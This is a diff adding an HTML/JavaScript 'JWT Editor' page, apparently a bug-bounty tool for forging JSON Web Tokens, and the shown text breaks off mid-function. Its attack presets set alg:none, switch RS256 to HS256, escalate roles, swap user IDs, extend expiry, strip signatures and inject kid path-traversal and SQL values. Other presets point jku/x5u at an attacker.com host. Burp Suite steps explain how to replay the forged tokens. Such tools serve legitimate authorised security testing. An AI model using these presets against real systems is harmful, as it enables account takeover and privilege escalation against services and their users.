@@ -1,0 +1,1004 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>JWT Editor — Bug Bounty Tool</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;500;600;700&family=Space+Grotesk:wght@400;500;600;700&display=swap');
+
+*, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+:root {
+  --bg: #0a0c10;
+  --s1: #0f1319;
+  --s2: #141921;
+  --s3: #1a2030;
+  --border: #1e2840;
+  --border2: #263350;
+  --text: #c9d4e8;
+  --muted: #4a5f80;
+  --dim: #2a3a55;
+  --header: #ff4d6b;
+  --payload: #f7b731;
+  --sig: #7c5cfc;
+  --green: #00e5a0;
+  --red: #ff4d6b;
+  --blue: #4d9fff;
+  --orange: #ff8c42;
+  --mono: 'JetBrains Mono', monospace;
+  --sans: 'Space Grotesk', sans-serif;
+}
+
+body {
+  background: var(--bg);
+  color: var(--text);
+  font-family: var(--sans);
+  min-height: 100vh;
+  overflow-x: hidden;
+}
+
+/* ── TOPBAR ── */
+.topbar {
+  background: var(--s1);
+  border-bottom: 1px solid var(--border);
+  padding: 0 24px;
+  height: 52px;
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  position: sticky;
+  top: 0;
+  z-index: 100;
+}
+
+.logo {
+  display: flex;
+  align-items: center;
+  gap: 10px;
+}
+
+.logo-mark {
+  width: 32px; height: 32px;
+  background: linear-gradient(135deg, var(--header), var(--payload));
+  border-radius: 6px;
+  display: flex; align-items: center; justify-content: center;
+  font-family: var(--mono); font-weight: 700; font-size: 13px;
+  color: #0a0c10;
+}
+
+.logo-text {
+  font-weight: 700; font-size: 16px; letter-spacing: .04em;
+}
+.logo-text span { color: var(--green); }
+
+.badge-passive {
+  font-family: var(--mono); font-size: 9px; letter-spacing: .18em;
+  color: var(--green); background: rgba(0,229,160,.08);
+  border: 1px solid rgba(0,229,160,.2);
+  padding: 3px 10px; border-radius: 20px;
+}
+
+/* ── LAYOUT ── */
+.layout {
+  display: grid;
+  grid-template-columns: 1fr 1fr;
+  grid-template-rows: auto auto;
+  gap: 1px;
+  background: var(--border);
+  min-height: calc(100vh - 52px);
+}
+
+.pane {
+  background: var(--s1);
+  display: flex;
+  flex-direction: column;
+}
+
+.pane-header {
+  padding: 12px 16px;
+  border-bottom: 1px solid var(--border);
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  flex-shrink: 0;
+}
+
+.pane-title {
+  font-size: 10px;
+  letter-spacing: .2em;
+  color: var(--muted);
+  font-family: var(--mono);
+  text-transform: uppercase;
+}
+
+/* ── INPUT PANE ── */
+#pane-input { grid-column: 1; grid-row: 1 / 3; }
+
+.jwt-input-wrap {
+  padding: 14px;
+  flex: 1;
+  display: flex;
+  flex-direction: column;
+  gap: 12px;
+}
+
+#jwt-raw {
+  width: 100%;
+  background: var(--bg);
+  border: 1px solid var(--border2);
+  border-radius: 6px;
+  padding: 14px;
+  font-family: var(--mono);
+  font-size: 12px;
+  color: var(--text);
+  resize: none;
+  min-height: 130px;
+  outline: none;
+  line-height: 1.6;
+  transition: border-color .2s;
+  word-break: break-all;
+}
+#jwt-raw:focus { border-color: var(--green); }
+#jwt-raw::placeholder { color: var(--muted); font-size: 11px; }
+
+.jwt-colored {
+  background: var(--bg);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  padding: 14px;
+  font-family: var(--mono);
+  font-size: 11px;
+  line-height: 1.8;
+  word-break: break-all;
+  min-height: 60px;
+}
+.jwt-colored .h { color: var(--header); }
+.jwt-colored .dot { color: var(--muted); }
+.jwt-colored .p { color: var(--payload); }
+.jwt-colored .s { color: var(--sig); }
+
+.btn-row { display: flex; gap: 8px; flex-wrap: wrap; }
+
+.btn {
+  font-family: var(--mono);
+  font-size: 10px;
+  letter-spacing: .1em;
+  padding: 7px 14px;
+  border-radius: 5px;
+  border: none;
+  cursor: pointer;
+  transition: all .15s;
+  font-weight: 500;
+}
+.btn:active { transform: scale(.97); }
+
+.btn-primary { background: var(--green); color: #0a0c10; }
+.btn-primary:hover { background: #00ffb3; }
+
+.btn-outline {
+  background: transparent;
+  border: 1px solid var(--border2);
+  color: var(--text);
+}
+.btn-outline:hover { border-color: var(--blue); color: var(--blue); }
+
+.btn-danger { background: rgba(255,77,107,.12); border: 1px solid rgba(255,77,107,.3); color: var(--red); }
+.btn-danger:hover { background: rgba(255,77,107,.2); }
+
+.btn-warn { background: rgba(247,183,49,.1); border: 1px solid rgba(247,183,49,.25); color: var(--payload); }
+.btn-warn:hover { background: rgba(247,183,49,.18); }
+
+.btn-purple { background: rgba(124,92,252,.12); border: 1px solid rgba(124,92,252,.3); color: var(--sig); }
+.btn-purple:hover { background: rgba(124,92,252,.2); }
+
+/* ── DECODED PARTS ── */
+.part-section {
+  margin-bottom: 14px;
+}
+
+.part-label {
+  font-family: var(--mono);
+  font-size: 9px;
+  letter-spacing: .2em;
+  margin-bottom: 6px;
+  display: flex;
+  align-items: center;
+  gap: 8px;
+}
+.part-label .dot-label {
+  width: 8px; height: 8px; border-radius: 50%; flex-shrink: 0;
+}
+
+.json-editor {
+  width: 100%;
+  background: var(--bg);
+  border: 1px solid var(--border2);
+  border-radius: 6px;
+  padding: 12px 14px;
+  font-family: var(--mono);
+  font-size: 11px;
+  color: var(--text);
+  resize: vertical;
+  min-height: 110px;
+  outline: none;
+  line-height: 1.7;
+  transition: border-color .2s;
+}
+.json-editor:focus { border-color: rgba(255,255,255,.25); }
+.json-editor.header-ed:focus { border-color: var(--header); }
+.json-editor.payload-ed:focus { border-color: var(--payload); }
+
+.sig-display {
+  background: var(--bg);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  padding: 10px 14px;
+  font-family: var(--mono);
+  font-size: 11px;
+  color: var(--sig);
+  word-break: break-all;
+  line-height: 1.6;
+}
+
+/* ── ATTACKS PANE ── */
+#pane-attacks { grid-column: 2; grid-row: 1; }
+
+.attack-list { padding: 12px 14px; display: flex; flex-direction: column; gap: 6px; }
+
+.attack-card {
+  background: var(--s2);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  overflow: hidden;
+  transition: border-color .15s;
+}
+.attack-card:hover { border-color: var(--border2); }
+
+.attack-head {
+  padding: 10px 14px;
+  display: flex;
+  align-items: center;
+  gap: 10px;
+  cursor: pointer;
+  user-select: none;
+}
+
+.attack-icon {
+  width: 26px; height: 26px;
+  border-radius: 5px;
+  display: flex; align-items: center; justify-content: center;
+  font-size: 13px;
+  flex-shrink: 0;
+}
+
+.attack-name { font-size: 13px; font-weight: 500; flex: 1; }
+.attack-sev {
+  font-family: var(--mono); font-size: 9px;
+  padding: 2px 8px; border-radius: 10px;
+  letter-spacing: .08em;
+}
+.sev-c { background: rgba(255,77,107,.12); color: var(--red); border: 1px solid rgba(255,77,107,.2); }
+.sev-h { background: rgba(255,140,66,.1); color: var(--orange); border: 1px solid rgba(255,140,66,.2); }
+.sev-m { background: rgba(77,159,255,.1); color: var(--blue); border: 1px solid rgba(77,159,255,.2); }
+
+.attack-body {
+  display: none;
+  padding: 0 14px 12px;
+  border-top: 1px solid var(--border);
+}
+.attack-body.open { display: block; }
+
+.attack-desc {
+  font-size: 12px;
+  color: var(--muted);
+  line-height: 1.65;
+  margin: 10px 0 10px;
+}
+
+.attack-btn { margin-top: 8px; }
+
+/* ── OUTPUT PANE ── */
+#pane-output { grid-column: 2; grid-row: 2; }
+
+.output-area { padding: 14px; flex: 1; display: flex; flex-direction: column; gap: 10px; }
+
+.output-token {
+  background: var(--bg);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  padding: 14px;
+  font-family: var(--mono);
+  font-size: 11px;
+  word-break: break-all;
+  line-height: 1.8;
+  min-height: 70px;
+  cursor: text;
+  user-select: all;
+}
+
+.copy-row { display: flex; gap: 8px; align-items: center; }
+
+.status-msg {
+  font-family: var(--mono);
+  font-size: 11px;
+  padding: 8px 12px;
+  border-radius: 5px;
+  display: none;
+}
+.status-msg.ok { display: block; background: rgba(0,229,160,.08); color: var(--green); border: 1px solid rgba(0,229,160,.15); }
+.status-msg.err { display: block; background: rgba(255,77,107,.08); color: var(--red); border: 1px solid rgba(255,77,107,.15); }
+.status-msg.warn { display: block; background: rgba(247,183,49,.08); color: var(--payload); border: 1px solid rgba(247,183,49,.15); }
+
+/* ── CLAIMS TABLE ── */
+.claims-table { width: 100%; border-collapse: collapse; font-family: var(--mono); font-size: 11px; margin-top: 6px; }
+.claims-table th { text-align: left; color: var(--muted); padding: 5px 8px; border-bottom: 1px solid var(--border); font-size: 9px; letter-spacing: .15em; }
+.claims-table td { padding: 6px 8px; border-bottom: 1px solid var(--border); vertical-align: top; }
+.claims-table td:first-child { color: var(--blue); white-space: nowrap; }
+.claims-table td:nth-child(2) { color: var(--text); word-break: break-all; }
+.claim-highlight { color: var(--orange) !important; }
+.claim-expired { color: var(--red) !important; }
+.claim-ok { color: var(--green) !important; }
+
+/* ── SCROLLABLE ── */
+.scrollable { overflow-y: auto; }
+.scrollable::-webkit-scrollbar { width: 3px; }
+.scrollable::-webkit-scrollbar-track { background: transparent; }
+.scrollable::-webkit-scrollbar-thumb { background: var(--border2); border-radius: 2px; }
+
+/* ── DIVIDER LABEL ── */
+.section-sep {
+  font-family: var(--mono); font-size: 9px; letter-spacing: .2em;
+  color: var(--dim); text-transform: uppercase;
+  display: flex; align-items: center; gap: 8px;
+  padding: 6px 0;
+}
+.section-sep::after { content: ''; flex: 1; height: 1px; background: var(--border); }
+
+/* ── TOOLTIP ── */
+.tip { position: relative; display: inline-block; }
+.tip .tiptext {
+  visibility: hidden; opacity: 0;
+  background: var(--s3); color: var(--text);
+  font-family: var(--mono); font-size: 10px;
+  border: 1px solid var(--border2);
+  padding: 4px 10px; border-radius: 4px;
+  position: absolute; bottom: 130%; left: 50%; transform: translateX(-50%);
+  white-space: nowrap; transition: opacity .15s; z-index: 10;
+}
+.tip:hover .tiptext { visibility: visible; opacity: 1; }
+
+/* RESPONSIVE */
+@media (max-width: 900px) {
+  .layout { grid-template-columns: 1fr; }
+  #pane-input { grid-column: 1; grid-row: 1; }
+  #pane-attacks { grid-column: 1; grid-row: 2; }
+  #pane-output { grid-column: 1; grid-row: 3; }
+}
+</style>
+</head>
+<body>
+
+<div class="topbar">
+  <div class="logo">
+    <div class="logo-mark">JWT</div>
+    <div class="logo-text">JWT <span>Editor</span></div>
+  </div>
+  <div style="display:flex;align-items:center;gap:10px">
+    <span style="font-family:var(--mono);font-size:9px;color:var(--muted)">bug bounty toolkit</span>
+    <div class="badge-passive">CLIENT-SIDE ONLY</div>
+  </div>
+</div>
+
+<div class="layout">
+
+  <!-- ══════════════════════════════════════
+       LEFT PANE — INPUT + DECODE
+  ══════════════════════════════════════ -->
+  <div class="pane scrollable" id="pane-input">
+    <div class="pane-header">
+      <span class="pane-title">01 — Token Input &amp; Editor</span>
+      <button class="btn btn-outline" onclick="clearAll()" style="padding:4px 10px;font-size:9px">CLEAR</button>
+    </div>
+
+    <div class="jwt-input-wrap">
+      <div>
+        <div style="font-family:var(--mono);font-size:9px;letter-spacing:.18em;color:var(--muted);margin-bottom:6px">RAW JWT TOKEN</div>
+        <textarea id="jwt-raw" placeholder="eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwicm9sZSI6InVzZXIiLCJpYXQiOjE1MTYyMzkwMjJ9.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c" oninput="decodeJWT()"></textarea>
+      </div>
+
+      <div>
+        <div style="font-family:var(--mono);font-size:9px;letter-spacing:.18em;color:var(--muted);margin-bottom:6px">COLOR BREAKDOWN</div>
+        <div class="jwt-colored" id="jwt-colored">
+          <span style="color:var(--muted);font-size:11px">Paste a JWT above to see it colored...</span>
+        </div>
+      </div>
+
+      <div class="section-sep">Decoded Parts</div>
+
+      <!-- HEADER -->
+      <div class="part-section">
+        <div class="part-label">
+          <div class="dot-label" style="background:var(--header)"></div>
+          <span style="color:var(--header)">HEADER</span>
+          <span style="color:var(--muted);font-size:9px">— algorithm, type</span>
+        </div>
+        <textarea class="json-editor header-ed" id="header-json" placeholder="{}" oninput="rebuildToken()" spellcheck="false" rows="4"></textarea>
+      </div>
+
+      <!-- PAYLOAD -->
+      <div class="part-section">
+        <div class="part-label">
+          <div class="dot-label" style="background:var(--payload)"></div>
+          <span style="color:var(--payload)">PAYLOAD</span>
+          <span style="color:var(--muted);font-size:9px">— claims, data</span>
+        </div>
+        <textarea class="json-editor payload-ed" id="payload-json" placeholder="{}" oninput="rebuildToken()" spellcheck="false" rows="8"></textarea>
+      </div>
+
+      <!-- SIGNATURE -->
+      <div class="part-section">
+        <div class="part-label">
+          <div class="dot-label" style="background:var(--sig)"></div>
+          <span style="color:var(--sig)">SIGNATURE</span>
+          <span style="color:var(--muted);font-size:9px">— original (read-only)</span>
+        </div>
+        <div class="sig-display" id="sig-display">—</div>
+      </div>
+
+      <!-- CLAIMS TABLE -->
+      <div class="section-sep">Claims Analysis</div>
+      <div id="claims-wrap" style="display:none">
+        <table class="claims-table" id="claims-table">
+          <thead><tr><th>CLAIM</th><th>VALUE</th><th>NOTE</th></tr></thead>
+          <tbody id="claims-body"></tbody>
+        </table>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- ══════════════════════════════════════
+       RIGHT-TOP PANE — ATTACKS
+  ══════════════════════════════════════ -->
+  <div class="pane scrollable" id="pane-attacks">
+    <div class="pane-header">
+      <span class="pane-title">02 — Attack Presets</span>
+      <span style="font-family:var(--mono);font-size:9px;color:var(--muted)">click to apply</span>
+    </div>
+
+    <div class="attack-list" id="attack-list">
+
+      <div class="attack-card">
+        <div class="attack-head" onclick="toggleAttack(this)">
+          <div class="attack-icon" style="background:rgba(255,77,107,.12)">🔓</div>
+          <span class="attack-name">Algorithm: none</span>
+          <span class="attack-sev sev-c">CRITICAL</span>
+          <span style="color:var(--muted);font-size:12px" class="arr">▼</span>
+        </div>
+        <div class="attack-body">
+          <div class="attack-desc">Set <code style="color:var(--red)">alg</code> to <code style="color:var(--red)">"none"</code> and strip the signature. Some servers skip signature verification when alg is none — allowing forged tokens with any payload.</div>
+          <div class="btn-row attack-btn">
+            <button class="btn btn-danger" onclick="applyNoneAlg()">Apply alg:none</button>
+            <button class="btn btn-outline" onclick="applyNoneAlgVariants()">Try variants (None / NONE)</button>
+          </div>
+        </div>
+      </div>
+
+      <div class="attack-card">
+        <div class="attack-head" onclick="toggleAttack(this)">
+          <div class="attack-icon" style="background:rgba(124,92,252,.12)">🔁</div>
+          <span class="attack-name">RS256 → HS256 Confusion</span>
+          <span class="attack-sev sev-c">CRITICAL</span>
+          <span style="color:var(--muted);font-size:12px" class="arr">▼</span>
+        </div>
+        <div class="attack-body">
+          <div class="attack-desc">Change <code style="color:var(--sig)">alg</code> from <code style="color:var(--sig)">RS256</code> to <code style="color:var(--sig)">HS256</code>. If the server uses the public RSA key as the HMAC secret, you can sign tokens with the public key which is often obtainable.</div>
+          <div class="btn-row attack-btn">
+            <button class="btn btn-purple" onclick="applyAlgChange('HS256')">Set alg: HS256</button>
+            <button class="btn btn-purple" onclick="applyAlgChange('HS384')">Set alg: HS384</button>
+            <button class="btn btn-purple" onclick="applyAlgChange('HS512')">Set alg: HS512</button>
+          </div>
+        </div>
+      </div>
+
+      <div class="attack-card">
+        <div class="attack-head" onclick="toggleAttack(this)">
+          <div class="attack-icon" style="background:rgba(255,140,66,.1)">👑</div>
+          <span class="attack-name">Privilege Escalation</span>
+          <span class="attack-sev sev-c">CRITICAL</span>
+          <span style="color:var(--muted);font-size:12px" class="arr">▼</span>
+        </div>
+        <div class="attack-body">
+          <div class="attack-desc">Modify <code style="color:var(--orange)">role</code>, <code style="color:var(--orange)">isAdmin</code>, <code style="color:var(--orange)">permissions</code>, or <code style="color:var(--orange)">scope</code> claims in the payload. Useful when server doesn't properly validate signature after decode.</div>
+          <div class="btn-row attack-btn">
+            <button class="btn btn-warn" onclick="injectClaim('role','admin')">role → admin</button>
+            <button class="btn btn-warn" onclick="injectClaim('isAdmin',true)">isAdmin → true</button>
+            <button class="btn btn-warn" onclick="injectClaim('role','superuser')">role → superuser</button>
+            <button class="btn btn-warn" onclick="injectClaim('permissions',['read','write','admin'])">permissions → all</button>
+          </div>
+        </div>
+      </div>
+
+      <div class="attack-card">
+        <div class="attack-head" onclick="toggleAttack(this)">
+          <div class="attack-icon" style="background:rgba(77,159,255,.1)">🔢</div>
+          <span class="attack-name">Subject / User ID Tampering</span>
+          <span class="attack-sev sev-c">CRITICAL</span>
+          <span style="color:var(--muted);font-size:12px" class="arr">▼</span>
+        </div>
+        <div class="attack-body">
+          <div class="attack-desc">Modify <code style="color:var(--blue)">sub</code>, <code style="color:var(--blue)">user_id</code>, or <code style="color:var(--blue)">userId</code> to another user's ID. Combined with alg:none this becomes a full account takeover vector.</div>
+          <div class="btn-row attack-btn">
+            <button class="btn btn-outline" onclick="injectSubPrompt()">Set sub / user_id</button>
+            <button class="btn btn-outline" onclick="injectClaim('sub','1')">sub → 1 (admin guess)</button>
+            <button class="btn btn-outline" onclick="injectClaim('user_id','0')">user_id → 0</button>
+          </div>
+        </div>
+      </div>
+
+      <div class="attack-card">
+        <div class="attack-head" onclick="toggleAttack(this)">
+          <div class="attack-icon" style="background:rgba(0,229,160,.08)">⏰</div>
+          <span class="attack-name">Expiry Manipulation</span>
+          <span class="attack-sev sev-h">HIGH</span>
+          <span style="color:var(--muted);font-size:12px" class="arr">▼</span>
+        </div>
+        <div class="attack-body">
+          <div class="attack-desc">Extend <code style="color:var(--green)">exp</code> claim to a far future date or remove it entirely. If server relies only on token validity without server-side revocation, extended tokens stay valid.</div>
+          <div class="btn-row attack-btn">
+            <button class="btn btn-primary" onclick="extendExp(1)">+1 year</button>
+            <button class="btn btn-primary" onclick="extendExp(10)">+10 years</button>
+            <button class="btn btn-outline" onclick="removeClaim('exp')">Remove exp</button>
+            <button class="btn btn-outline" onclick="removeClaim('nbf')">Remove nbf</button>
+          </div>
+        </div>
+      </div>
+
+      <div class="attack-card">
+        <div class="attack-head" onclick="toggleAttack(this)">
+          <div class="attack-icon" style="background:rgba(255,77,107,.08)">🔑</div>
+          <span class="attack-name">kid / jku / x5u Injection</span>
+          <span class="attack-sev sev-c">CRITICAL</span>
+          <span style="color:var(--muted);font-size:12px" class="arr">▼</span>
+        </div>
+        <div class="attack-body">
+          <div class="attack-desc"><code style="color:var(--red)">kid</code> (Key ID) can lead to SQL injection or path traversal if used in a DB query. <code style="color:var(--red)">jku</code>/<code style="color:var(--red)">x5u</code> can be set to an attacker-controlled URL serving a malicious JWK.</div>
+          <div class="btn-row attack-btn">
+            <button class="btn btn-danger" onclick="injectHeader('kid','../../dev/null')">kid path traversal</button>
+            <button class="btn btn-danger" onclick="injectHeader('kid',\"' OR 1=1--\")">kid SQL inject</button>
+            <button class="btn btn-danger" onclick="injectHeader('jku','https://attacker.com/jwks.json')">jku SSRF</button>
+            <button class="btn btn-danger" onclick="injectHeader('x5u','https://attacker.com/cert.pem')">x5u inject</button>
+          </div>
+        </div>
+      </div>
+
+      <div class="attack-card">
+        <div class="attack-head" onclick="toggleAttack(this)">
+          <div class="attack-icon" style="background:rgba(247,183,49,.08)">🌐</div>
+          <span class="attack-name">Audience / Issuer Confusion</span>
+          <span class="attack-sev sev-h">HIGH</span>
+          <span style="color:var(--muted);font-size:12px" class="arr">▼</span>
+        </div>
+        <div class="attack-body">
+          <div class="attack-desc">Modify <code style="color:var(--payload)">iss</code> (issuer) and <code style="color:var(--payload)">aud</code> (audience) claims. Some services accept tokens from different services if they share the same signing key — cross-service token reuse.</div>
+          <div class="btn-row attack-btn">
+            <button class="btn btn-warn" onclick="injectClaim('iss','https://accounts.google.com')">iss → google</button>
+            <button class="btn btn-warn" onclick="injectClaim('aud','api.target.com')">Set aud</button>
+            <button class="btn btn-outline" onclick="removeClaim('iss')">Remove iss</button>
+          </div>
+        </div>
+      </div>
+
+      <div class="attack-card">
+        <div class="attack-head" onclick="toggleAttack(this)">
+          <div class="attack-icon" style="background:rgba(77,159,255,.08)">📋</div>
+          <span class="attack-name">Blank / Null Signature</span>
+          <span class="attack-sev sev-m">MEDIUM</span>
+          <span style="color:var(--muted);font-size:12px" class="arr">▼</span>
+        </div>
+        <div class="attack-body">
+          <div class="attack-desc">Some libraries accept tokens with empty or null signature when alg is present. Test by stripping signature while keeping the trailing dot.</div>
+          <div class="btn-row attack-btn">
+            <button class="btn btn-outline" onclick="applyEmptySig()">Strip signature (keep dot)</button>
+            <button class="btn btn-outline" onclick="applyNullSig()">Set sig to "null"</button>
+          </div>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- ══════════════════════════════════════
+       RIGHT-BOTTOM PANE — OUTPUT
+  ══════════════════════════════════════ -->
+  <div class="pane scrollable" id="pane-output">
+    <div class="pane-header">
+      <span class="pane-title">03 — Modified Token Output</span>
+    </div>
+
+    <div class="output-area">
+      <div id="status-msg" class="status-msg">Ready</div>
+
+      <div>
+        <div style="font-family:var(--mono);font-size:9px;letter-spacing:.18em;color:var(--muted);margin-bottom:6px">FORGED TOKEN (unsigned — test with alg:none server)</div>
+        <div class="output-token jwt-colored" id="output-token">
+          <span style="color:var(--muted)">Modify a part above or apply an attack preset...</span>
+        </div>
+      </div>
+
+      <div class="copy-row">
+        <button class="btn btn-primary" onclick="copyToken()">Copy Token</button>
+        <button class="btn btn-outline" onclick="copyHeader()">Copy Header</button>
+        <button class="btn btn-outline" onclick="copyPayload()">Copy Payload</button>
+        <button class="btn btn-warn" onclick="exportAll()">Export JSON</button>
+      </div>
+
+      <div class="section-sep">Burp Suite Usage</div>
+      <div style="background:var(--bg);border:1px solid var(--border);border-radius:6px;padding:12px 14px;font-family:var(--mono);font-size:10px;color:var(--muted);line-height:1.9">
+        <div style="color:var(--green);margin-bottom:6px"># How to use this token in Burp Suite</div>
+        <div>1. Copy the modified token above</div>
+        <div>2. Intercept a request in Burp Proxy</div>
+        <div>3. Find the <span style="color:var(--payload)">Authorization: Bearer</span> header</div>
+        <div>4. Replace the old JWT with copied token</div>
+        <div>5. Forward — observe server response</div>
+        <div style="margin-top:8px;color:var(--orange)"># Test in Repeater for repeated testing</div>
+        <div>Right-click request → Send to Repeater</div>
+        <div>Modify token in Repeater → Send</div>
+      </div>
+
+      <div class="section-sep">Token Diff</div>
+      <div id="diff-wrap" style="display:none">
+        <div style="font-family:var(--mono);font-size:10px;line-height:1.8" id="diff-output"></div>
+      </div>
+      <div id="diff-empty" style="font-family:var(--mono);font-size:10px;color:var(--muted)">Diff appears when payload is modified</div>
+
+    </div>
+  </div>
+
+</div>
+
+<script>
+let originalParts = { h: '', p: '', s: '' };
+let originalPayload = {};
+
+// ── DECODE ──────────────────────────────────────────────────────────────
+function b64urlDecode(str) {
+  str = str.replace(/-/g, '+').replace(/_/g, '/');
+  while (str.length % 4) str += '=';
+  try { return atob(str); } catch(e) { return null; }
+}
+
+function b64urlEncode(str) {
+  return btoa(unescape(encodeURIComponent(str)))
+    .replace(/\+/g, '-').replace(/\//g, '_').replace(/=/g, '');
+}
+
+function decodeJWT() {
+  const raw = document.getElementById('jwt-raw').value.trim();
+  if (!raw) { clearDisplay(); return; }
+
+  const parts = raw.split('.');
+  if (parts.length < 2) { showStatus('Invalid JWT format — needs at least 2 parts separated by "."', 'err'); return; }
+
+  originalParts = { h: parts[0] || '', p: parts[1] || '', s: parts[2] || '' };
+
+  // Color breakdown
+  const col = document.getElementById('jwt-colored');
+  col.innerHTML = `<span class="h">${escHtml(parts[0])}</span><span class="dot">.</span><span class="p">${escHtml(parts[1])}</span><span class="dot">.</span><span class="s">${escHtml(parts[2] || '')}</span>`;
+
+  // Decode header
+  const hRaw = b64urlDecode(parts[0]);
+  try {
+    const h = JSON.parse(hRaw);
+    document.getElementById('header-json').value = JSON.stringify(h, null, 2);
+  } catch(e) { document.getElementById('header-json').value = hRaw || ''; }
+
+  // Decode payload
+  const pRaw = b64urlDecode(parts[1]);
+  try {
+    const p = JSON.parse(pRaw);
+    originalPayload = JSON.parse(JSON.stringify(p));
+    document.getElementById('payload-json').value = JSON.stringify(p, null, 2);
+    renderClaims(p);
+  } catch(e) { document.getElementById('payload-json').value = pRaw || ''; }
+
+  // Signature
+  document.getElementById('sig-display').textContent = parts[2] || '(empty)';
+
+  rebuildToken();
+  showStatus('JWT decoded successfully — edit header or payload then copy the modified token', 'ok');
+}
+
+function renderClaims(p) {
+  const tbody = document.getElementById('claims-body');
+  tbody.innerHTML = '';
+  const now = Math.floor(Date.now()/1000);
+
+  const notes = {
+    sub: 'Subject — user identity (IDOR target)',
+    iss: 'Issuer — validate against expected domain',
+    aud: 'Audience — check cross-service reuse',
+    exp: 'Expiry — test if server enforces this',
+    iat: 'Issued at',
+    nbf: 'Not before',
+    jti: 'JWT ID — replay prevention (if used)',
+    role: '⚠ Privilege claim — escalation target',
+    roles: '⚠ Privilege claim — escalation target',
+    isAdmin: '⚠ Admin flag — escalation target',
+    permissions: '⚠ Permissions — escalation target',
+    scope: '⚠ OAuth scope — escalation target',
+    email: 'Email — possible IDOR correlation',
+    user_id: '⚠ User ID — IDOR / account swap',
+    userId: '⚠ User ID — IDOR / account swap',
+    admin: '⚠ Admin flag — escalation target',
+  };
+
+  const highRisk = ['role','roles','isAdmin','admin','permissions','scope','user_id','userId'];
+
+  for (const [k, v] of Object.entries(p)) {
+    const tr = document.createElement('tr');
+    let valStr = JSON.stringify(v);
+    let noteStr = notes[k] || '';
+    let valClass = '';
+
+    if (k === 'exp') {
+      const expired = v < now;
+      valStr = v + ' (' + new Date(v*1000).toLocaleString() + ')';
+      valClass = expired ? 'claim-expired' : 'claim-ok';
+      noteStr = expired ? '❌ EXPIRED' : '✓ Valid';
+    }
+    if (k === 'iat') valStr = v + ' (' + new Date(v*1000).toLocaleString() + ')';
+    if (highRisk.includes(k)) valClass = 'claim-highlight';
+
+    tr.innerHTML = `<td>${escHtml(k)}</td><td class="${valClass}">${escHtml(valStr)}</td><td style="color:var(--muted);font-size:10px">${noteStr}</td>`;
+    tbody.appendChild(tr);
+  }
+  document.getElementById('claims-wrap').style.display = 'block';
+}
+
+// ── REBUILD ──────────────────────────────────────────────────────────────
+function rebuildToken() {
+  try {
+    const hText = document.getElementById('header-json').value.trim();
+    const pText = document.getElementById('payload-json').value.trim();
+    if (!hText || !pText) return;
+
+    JSON.parse(hText); JSON.parse(pText); // validate
+
+    const newH = b64urlEncode(hText);
+    const newP = b64urlEncode(pText);
+    const sig = originalParts.s || '';
+
+    const newToken = `${newH}.${newP}.${sig}`;
+    const outEl = document.getElementById('output-token');
+    outEl.innerHTML = `<span class="h">${escHtml(newH)}</span><span class="dot">.</span><span class="p">${escHtml(newP)}</span><span class="dot">.</span><span class="s">${escHtml(sig)}</span>`;
+    outEl.dataset.raw = newToken;
+
+    renderDiff();
+  } catch(e) {
+    showStatus('JSON parse error: ' + e.message, 'err');
+  }
+}
+
+function renderDiff() {
+  try {
+    const cur = JSON.parse(document.getElementById('payload-json').value);
+    const orig = originalPayload;
+    const allKeys = new Set([...Object.keys(orig), ...Object.keys(cur)]);
+    let html = '';
+    let changed = false;
+    for (const k of allKeys) {
+      const ov = JSON.stringify(orig[k]);
+      const nv = JSON.stringify(cur[k]);
+      if (ov !== nv) {
+        changed = true;
+        if (orig[k] === undefined) {
+          html += `<div style="color:var(--green)">+ ${escHtml(k)}: ${escHtml(nv)}</div>`;
+        } else if (cur[k] === undefined) {
+          html += `<div style="color:var(--red)">- ${escHtml(k)}: ${escHtml(ov)}</div>`;
+        } else {
+          html += `<div style="color:var(--red)">~ ${escHtml(k)}: ${escHtml(ov)}</div>`;
+          html += `<div style="color:var(--green)">~ ${escHtml(k)}: ${escHtml(nv)}</div>`;
+        }
+      }
+    }
+    if (changed) {
+      document.getElementById('diff-wrap').style.display = 'block';
+      document.getElementById('diff-empty').style.display = 'none';
+      document.getElementById('diff-output').innerHTML = html;
+    } else {
+      document.getElementById('diff-wrap').style.display = 'none';
+      document.getElementById('diff-empty').style.display = 'block';
+    }
+  } catch(e) {}
+}
+
+// ── ATTACKS ──────────────────────────────────────────────────────────────
+function applyNoneAlg() {
+  const h = getHeaderObj();
+  if (!h) return;
+  h.alg = 'none';
+  setHeader(h);
+  // strip signature
+  originalParts.s = '';
+  rebuildToken();
+  showStatus('alg:none applied + signature stripped. Test this token directly — many servers still validate alg field, try variants too.', 'warn');
+}
+
+function applyNoneAlgVariants() {
+  const variants = ['none','None','NONE','nOnE'];
+  const h = getHeaderObj();
+  if (!h) return;
+  h.alg = variants[Math.floor(Math.random()*variants.length)];
+  setHeader(h);
+  originalParts.s = '';
+  rebuildToken();
+  showStatus(`alg set to "${h.alg}" — try all 4 variants: none, None, NONE, nOnE`, 'warn');
+}
+
+function applyAlgChange(alg) {
+  const h = getHeaderObj();
+  if (!h) return;
+  h.alg = alg;
+  setHeader(h);
+  rebuildToken();
+  showStatus(`Algorithm changed to ${alg}. For RS256→HS256 attack, sign the new header.payload with the server's RSA public key as HMAC secret.`, 'warn');
+}
+
+function injectClaim(key, val) {
+  const p = getPayloadObj();
+  if (!p) return;
+  p[key] = val;
+  setPayload(p);
+  rebuildToken();
+  renderClaims(p);
+  showStatus(`Claim "${key}" set to ${JSON.stringify(val)}. Now copy token and test with alg:none or original sig.`, 'ok');
+}
+
+function injectHeader(key, val) {
+  const h = getHeaderObj();
+  if (!h) return;
+  h[key] = val;
+  setHeader(h);
+  rebuildToken();
